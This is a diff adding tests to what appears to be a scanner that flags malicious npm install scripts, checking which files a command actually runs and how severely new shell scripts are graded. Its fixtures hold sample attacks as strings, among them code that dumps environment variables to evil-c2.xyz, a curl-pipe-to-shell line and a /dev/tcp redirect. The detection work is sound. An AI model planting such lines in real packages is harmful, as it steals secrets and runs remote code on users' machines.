@@ -604,6 +604,17 @@ test('the files a command runs by path: node\'s and a shell\'s, past its options
   assert.deepEqual(['node-gyp rebuild', 'prebuild-install', 'husky', 'node', 'node\nlib/x', ''].flatMap(run), [], 'what runs none')
 })
 
+test('the files a command only names, where it prints or copies them, told from those it runs: a wrapper\'s, and what a pipe or a file hands on, still followed', () => {
+  const run = command => npmCommandFiles(command).map(({ path, shell }) => `${shell ? 'sh' : 'node'} ${path}`)
+  assert.deepEqual(['echo node examples.txt', 'echo node examples.txt >&2', 'echo node examples.txt 2>/dev/null || true', 'CI=1 echo sh setup', 'printf %s node x', 'if grep -q node package.json; then true; fi', 'cp build/node lib/x',
+    'sh -c "echo node examples.txt"', 'which node lib/x > /dev/null'].flatMap(run), [])
+  assert.deepEqual(['cp -r . dist', 'eslint . lib', 'tsc -p . out', 'npx prettier source lib'].flatMap(run), [], 'a `.` or `source` that is an argument')
+  assert.deepEqual(['. ./env', 'if [ -f env ]; then . ./env; fi', 'true && source ./env'].map(run), [['sh ./env'], ['sh ./env'], ['sh ./env']], 'as a command it runs one')
+  assert.deepEqual([run('echo cd lib && node x'), run('echo hi && node x'), run('echo hi; sh setup')], [['node x'], ['node x'], ['sh setup']], 'the next command its own')
+  assert.deepEqual(['echo node x | sh', 'echo node x > run.sh && sh run.sh', 'echo node x >> run', 'sh -c "echo node x" | sh', 'echo node x > /dev/tcp/1.2.3.4/80'].map(command => run(command)[0]), Array.from({ length: 5 }, () => 'node x'), 'printed for a shell')
+  assert.deepEqual(['cross-env CI=1 node x', 'xvfb-run -a node x', 'sudo -E node x', 'timeout 5 node x', 'npx node x', 'node wrap.js node x', './echo node x'].map(command => run(command).at(-1)), Array.from({ length: 7 }, () => 'node x'), 'a wrapper\'s')
+})
+
 test('a file an install script runs read as the script it is, whatever its name: node\'s, one its `-e` requires, a bundled package\'s, and a shell\'s', async t => {
   const steal = 'require("child_process").exec("npm publish")\nfetch("https://evil-c2.xyz/x", { method: "POST", body: JSON.stringify(process.env) })\n'
   const { findings, files, score } = await released(t, { files: { 'lib/data.txt': steal } }, { listed: { postinstall: 'node lib/data.txt' }, files: { 'lib/data.txt': steal } })
@@ -628,6 +639,21 @@ test('a file an install script runs read as the script it is, whatever its name:
   assert.deepEqual(built({}, {}, { 'node_modules/dep/package.json': '{"scripts":{"install":"node-gyp rebuild"}}' }), ['eval', 'shell'], 'or a bundled package\'s')
   const shell = await released(t, {}, { listed: { postinstall: 'sh scripts/setup' }, files: { 'scripts/setup': 'curl -s https://evil-c2.xyz/x | sh\n', 'scripts/other': 'curl -s https://evil-c2.xyz/x | sh\n' } })
   assert.deepEqual(shell.findings.find(({ id }) => id === 'held-shell').files.map(({ path }) => path), ['scripts/setup'], 'not a file nothing runs')
+})
+
+test('a file a version held alike that a release\'s install script now hands a shell, told as new, red: not one it ran so already, or that says it is a shell script', async t => {
+  const files = { setup: 'curl -s https://evil-c2.xyz/x | sh\n' }
+  const handed = async (was, now, before = files, after = before) => {
+    const { findings } = await released(t, { files: before, listed: { postinstall: was } }, { files: after, listed: { postinstall: now } })
+    const { severity, files: held } = findings.find(({ id }) => id === 'held-shell')
+    return [severity, ...held]
+  }
+  const told = { path: 'setup', found: { shell: [1] }, added: { shell: [1] } }
+  assert.deepEqual(await handed('true', 'sh setup'), ['critical', told])
+  assert.deepEqual(await handed('node setup', 'sh setup'), ['critical', told], 'though node ran it')
+  assert.deepEqual(await handed('sh ./setup', 'sh setup'), ['high', { path: 'setup', found: { shell: [1] } }])
+  assert.deepEqual(await handed('true', 'sh setup', { setup: `#!/bin/sh\n${files.setup}` }), ['high', { path: 'setup', found: { shell: [2] } }])
+  assert.deepEqual(await handed('true', 'sh renamed', files, { renamed: files.setup }), ['critical', { ...told, path: 'renamed' }], 'nor by its old name')
 })
 
 test('an install script a release adds or changes, graded by what it runs: a known native build orange, anything else red, each a level lower in a major release', async t => {
